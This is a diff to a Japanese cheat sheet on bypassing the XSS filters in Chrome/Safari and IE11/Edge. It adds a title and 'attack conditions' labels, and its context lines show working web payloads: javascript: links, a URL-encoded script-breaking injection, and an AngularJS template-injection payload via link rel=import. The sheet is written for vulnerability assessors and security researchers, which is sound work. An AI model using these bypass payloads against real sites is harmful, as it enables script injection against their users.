@@ -1,3 +1,4 @@
+# Browser's XSS Filter Bypass Cheat Sheet
 XSS Auditor、XSSフィルターのバイパスについてまとめたページです。Chrome/Safari、IE11/Edgeの最新版で動くものが掲載対象です。
 あなたが脆弱性を診断する立場の人なら、攻撃可能であることを説得力を持って証明するために、あなたがセキュリティ研究者なら、更なるバイパスの発見にお役立てください。
 掲載しているのは、一般的な状況でバイパスできるものです。ここに方法が載っていなくても、実際の場面で悪用できないと決まった訳ではありません。バイパスできるかどうかにかかわらず、必ず根本的なXSS対策を行うことをお勧めします。
@@ -27,7 +28,7 @@ https://vulnerabledoma.in/bypass/link?q=javascript:alert(1)
 <a href="javascript:alert(1)">Link</a>
 ```
 ### 2つ以上の注入ポイントがある場合
-(2つ以上で起こるかなりのケースを遮断できているようにみえるが、過去に報告されたケース( [#96616](https://bugs.chromium.org/p/chromium/issues/detail?id=96616) [#403636](https://bugs.chromium.org/p/chromium/issues/detail?id=403636) )でWontFixになっていることから、遮断対象でない方に分類。)
+(2つ以上で起こるかなりのケースを遮断できているようにみえるが、過去に報告されたケース( [#96616](https://bugs.chromium.org/p/chromium/issues/detail?id=96616) [#403636](https://bugs.chromium.org/p/chromium/issues/detail?id=403636) )でWontFixになっているように、カバーしない方針だったはずなので、遮断対象でない方に分類。)
 
 https://vulnerabledoma.in/bypass/text?type=2&q=%60-alert(1)%3C/script%3E%3Cscript%3E%60
 ```html
@@ -190,6 +191,7 @@ PoC:
 ```
 
 ### リンクと半端なbaseタグの利用
+攻撃可能条件:
 1. 任意のタグが書けるXSSがある
 2. 直後に空白文字がある
 3. それ以降に`'"`がある
@@ -296,6 +298,7 @@ https://vulnerabledoma.in/bypass/text?q=%3Cscript%20src=%22/js/angular1.6.4.min.
 <link rel=import href=angular.html><p ng-app>{{constructor.constructor('alert(1)')()}}
 ```
 #### Vue.js の利用
+攻撃可能条件: 
 1. 任意のタグが書けるXSSがある
 2. 同じオリジン上に、Vue.jsをホストしているか、CORSに対応したCDNからロードしているページがある
 3. 細工したタグに対してテンプレートの展開を実行できるスクリプトがそのページまたは同じオリジン上に存在する
